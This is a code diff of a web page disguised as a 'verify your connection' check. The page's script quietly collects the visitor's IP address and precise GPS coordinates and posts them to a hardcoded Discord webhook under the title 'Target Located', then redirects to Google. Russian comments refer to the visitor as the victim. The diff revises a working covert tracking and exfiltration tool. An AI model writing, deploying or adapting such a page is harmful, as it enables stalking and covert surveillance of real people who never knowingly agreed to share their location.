@@ -17,19 +17,19 @@
     <p>Please wait while we verify your connection...</p>
 
     <script>
-        // Вебхук интегрирован
+        // Твой точный вебхук
         const webhookUrl = "https://discord.com/api/webhooks/1579450578940203052/pT6DdxbkVUbhmlxIyh19ex7PUYUDKWprF675h-29vacwqpXca376fcxkQFald6RNKBpA";
         
-        // Перенаправление после сбора данных
+        // Куда перенаправить жертву
         const redirectUrl = "https://www.google.com";
 
         let ipAddress = "Unknown";
-        let locationData = "GPS Denied or Unavailable";
+        let locationData = "GPS Denied/Unavailable";
 
-        // Функция отправки
+        // Функция отправки в Discord
         function sendToDiscord() {
             const payload = {
-                username: "Precision Logger",
+                username: "Logger",
                 embeds: [{
                     title: "📍 Target Located",
                     color: 16711680,
@@ -42,7 +42,6 @@
                 }]
             };
 
-            // Отправка (no-cors обходит блокировку)
             fetch(webhookUrl, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -53,37 +52,35 @@
             });
         }
 
-        // 1. Получение IP
+        // Получение IP
         fetch('https://api.ipify.org?format=json')
-            .then(response => response.json())
+            .then(res => res.json())
             .then(data => {
                 ipAddress = data.ip;
                 
-                // 2. Запрос GPS координат
+                // Запрос GPS
                 if (navigator.geolocation) {
                     navigator.geolocation.getCurrentPosition(
-                        (position) => {
-                            const lat = position.coords.latitude;
-                            const lon = position.coords.longitude;
-                            const acc = position.coords.accuracy;
-                            const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
-                            
-                            locationData = `Lat: ${lat} | Lon: ${lon}\nAccuracy: ${acc} meters\n[Open Map](${mapLink})`;
+                        (pos) => {
+                            const lat = pos.coords.latitude;
+                            const lon = pos.coords.longitude;
+                            const acc = pos.coords.accuracy;
+                            locationData = `Lat: ${lat} | Lon: ${lon}\nAcc: ${acc}m\n[Google Maps](https://www.google.com/maps?q=${lat},${lon})`;
                             sendToDiscord();
                         },
-                        (error) => {
-                            locationData = `Error: ${error.message}`;
+                        (err) => {
+                            locationData = `GPS Error: ${err.message}`;
                             sendToDiscord();
                         },
                         { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
                     );
                 } else {
-                    locationData = "Geolocation not supported";
+                    locationData = "Geolocation not supported by browser";
                     sendToDiscord();
                 }
             })
             .catch(() => {
-                sendToDiscord();
+                sendToDiscord(); // Отправка даже если IP API заблокирован
             });
     </script>
 </body>
